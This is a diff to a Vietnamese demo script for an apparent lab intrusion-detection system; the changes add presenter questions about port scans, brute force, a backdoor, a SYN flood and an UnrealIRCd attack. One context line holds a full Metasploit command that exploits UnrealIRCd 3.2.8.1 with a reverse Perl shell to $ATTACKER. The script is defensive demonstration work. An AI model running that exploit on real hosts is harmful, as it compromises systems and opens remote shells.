@@ -113,6 +113,7 @@ if banner 1 "Dò quét cổng (recon) — chứng minh bộ đọc gói TCP"; th
     ask "quét cổng này từ IP nào, chạm vào bao nhiêu cổng, những cổng nào mở?"
     ask "có HTTP request nào từ IP đó không, request vào những đường dẫn gì?"
     ask "đây là kiểu tấn công gì? (port scan, web recon, hay chỉ probe?)"
+    ask "có những dấu hiệu, đặc trưng nào cho thấy đây là tấn công?"
     act "ở chế độ Full Auto, hệ thống tự 'Chặn IP' nguồn quét (tự gỡ sau 30 phút)."
 fi
 
@@ -180,6 +181,7 @@ if banner 2 "Dò mật khẩu đăng nhập web (admin) — brute force"; then
     eye "Full Auto BẬT: hệ thống tự 'Chặn IP' $ATTACKER (tự gỡ sau 30 phút). Full Auto TẮT: chỉ đề xuất, cần phê duyệt."
     ask "đăng nhập thất bại bao nhiêu lần, có lần nào thành công chưa?"
     ask "điểm 75 này từ đâu ra? (xem khối 'Phép tính khớp điểm' — bấm luật để nhảy tới rule thật)"
+    ask "có những dấu hiệu, đặc trưng nào cho thấy đây là tấn công?"
     act "nếu chưa bật Full Auto: tab Trợ lý ứng phó AI → 'Chặn IP' nguồn $ATTACKER (cần phê duyệt)."
 fi
 
@@ -220,8 +222,10 @@ PYEOF
     eye "sự cố 'Web Application Compromise' (~85đ): command injection → chạy file upload → root → kết nối ra ngoài."
     eye "tab Cây tiến trình: Flask(app.py) → sh → python(backdoor.py) → bash. Node độc hại nổi đỏ, có line nối cha→con."
     eye "tab Diễn biến: chuỗi 'Thực thi file vừa upload' + 'Kết nối điều khiển ngược' được gắn bằng chứng."
-    ask "backdoor.py được chạy từ tiến trình nào, SHA-256 là gì?"
+    eye "SHA-256 của backdoor.py xem ở tab Bằng chứng (chuỗi 'sha256 …') — QA không trả hash nhanh nên đừng hỏi hash khi demo."
+    ask "backdoor.py được chạy từ tiến trình nào?"
     ask "có kết nối ra ngoài (reverse shell) không, tới IP:cổng nào?"
+    ask "có những dấu hiệu, đặc trưng nào cho thấy đây là tấn công?"
     act "Trợ lý ứng phó AI → 'Dừng tiến trình' python backdoor.py (kiểm PID + thời điểm khởi tạo), rồi 'Chặn IP' $ATTACKER, hoặc 'Cô lập máy'."
 fi
 
@@ -274,7 +278,9 @@ if banner 4 "SYN flood (DDoS) — phát hiện bằng mô hình Random Forest"; 
         eye "sự cố 'Ddos syn flood' (85đ, CRITICAL, bỏ qua EMA): mô hình prob≈1.0, MITRE T1499.001."
         eye "tab Phân tích AI: 9 đặc trưng cửa sổ (syn_recv_max, listen_drops_rate...) và nhãn 'tấn công'."
         ask "vì sao sự cố này là SYN flood, dựa trên đặc trưng nào?"
-        ask "lưu lượng SYN đến từ một IP hay nhiều IP (giả nguồn)?"
+        ask "điểm 85 này từ đâu ra, có bỏ qua EMA không?"
+        ask "có những dấu hiệu, đặc trưng nào cho thấy đây là tấn công?"
+        eye "nguồn giả (hping3 --rand-source): telemetry SYN chỉ đo đặc trưng cửa sổ + syn_volume, KHÔNG lưu IP nguồn — đừng hỏi QA 'từ IP nào' (rơi xuống mô hình, chậm)."
         act "Trợ lý ứng phó AI → phê duyệt 'syn_protect' trên máy $VICTIM (bật tcp_syncookies + giới hạn tốc độ SYN, tự gỡ sau 600s)."
         act "sau khi bật syn_protect: bắn lại đợt nữa để cho hội đồng thấy số gói lọt vào giảm hẳn."
     fi
@@ -290,6 +296,9 @@ if banner 5 "Dịch vụ mạng sinh shell — UnrealIRCd 3.2.8.1 backdoor (KB2)
         run msfconsole -q -x "use exploit/unix/irc/unreal_ircd_3281_backdoor; set RHOSTS $VICTIM; set RPORT $IRC_PORT; set PAYLOAD cmd/unix/reverse_perl; set LHOST $ATTACKER; set LPORT 4445; run; sleep 3; sessions -C id; sessions -C 'whoami; uname -a'; exit -y"
     fi
     eye "rule khớp shell do ircd sinh ra (ParentImage endswith /ircd — sống <1s vẫn bắt được vì chạy trên sự kiện exec)."
+    ask "tiến trình nào sinh ra shell, tiến trình cha là gì?"
+    ask "có kết nối ra ngoài không, tới IP:cổng nào?"
+    ask "có những dấu hiệu, đặc trưng nào cho thấy đây là tấn công?"
     eye "mở Rule Assistant: sinh lại rule này từ mô tả tiếng Việt → validator đạt + dry-run 24h ra số lần khớp thật."
 fi
 
